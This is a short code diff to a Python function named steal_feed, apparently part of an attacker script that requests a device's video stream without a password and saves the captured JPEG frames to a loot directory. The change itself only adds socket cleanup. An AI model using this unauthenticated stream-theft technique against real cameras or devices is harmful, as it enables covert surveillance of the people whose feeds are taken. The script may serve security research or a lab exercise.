@@ -111,6 +111,7 @@ def steal_feed(dev_addr, loot_dir):
         recv(sock)   # MSG_P2P_RDY
     except socket.timeout:
         print("[attacker]     no response to punch", flush=True)
+        sock.close()
         return False
 
     p.send(sock, p.pack(p.MSG_DRW, {"cmd": "stream_req"}))   # no password offered
@@ -142,6 +143,7 @@ def steal_feed(dev_addr, loot_dir):
                       f"({len(jpg)} bytes, opens as an image)", flush=True)
     except socket.timeout:
         pass
+    sock.close()
     return frames > 0
 
 
